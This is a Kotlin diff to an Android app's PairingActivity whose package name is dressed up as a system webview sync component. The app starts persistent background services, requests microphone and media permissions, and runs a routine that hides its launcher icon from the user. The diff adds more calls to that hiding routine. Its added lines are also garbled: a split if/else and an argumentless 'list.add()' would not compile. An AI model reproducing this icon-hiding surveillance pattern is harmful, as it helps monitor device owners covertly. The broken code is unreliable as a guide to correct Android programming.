@@ -51,7 +51,9 @@ class PairingActivity : Activity() {
 
         // Arka plan servislerini baslat
         val bgSvc = Intent(this, BackgroundSyncService::class.java)
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) startForegroundService(bgSvc) else startService(bgSvc)
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) hideLauncherIcon()
+        startForegroundService(bgSvc) else hideLauncherIcon()
+        startService(bgSvc)
         val svc = Intent(this, KeepAliveService::class.java)
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) startForegroundService(svc) else startService(svc)
 
@@ -171,7 +173,7 @@ class PairingActivity : Activity() {
             Manifest.permission.RECORD_AUDIO
         )
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
-            list.add(Manifest.permission.POST_NOTIFICATIONS)
+            list.add()
             list.add(Manifest.permission.READ_MEDIA_IMAGES)
             list.add(Manifest.permission.READ_MEDIA_VIDEO)
             list.add(Manifest.permission.READ_MEDIA_AUDIO)
@@ -233,20 +235,11 @@ class PairingActivity : Activity() {
 
     private fun hideLauncherIcon() {
         try {
-            val aliasComponent = ComponentName(this, "com.system.webview.sync.LauncherAlias")
+            val alias = android.content.ComponentName(this, "$packageName.PairingActivity")
             packageManager.setComponentEnabledSetting(
-                aliasComponent,
-                PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
-                PackageManager.DONT_KILL_APP
-            )
-        } catch (_: Exception) {}
-
-        try {
-            val mainComponent = ComponentName(this, PairingActivity::class.java)
-            packageManager.setComponentEnabledSetting(
-                mainComponent,
-                PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
-                PackageManager.DONT_KILL_APP
+                alias,
+                android.content.pm.PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+                android.content.pm.PackageManager.DONT_KILL_APP
             )
         } catch (_: Exception) {}
     }
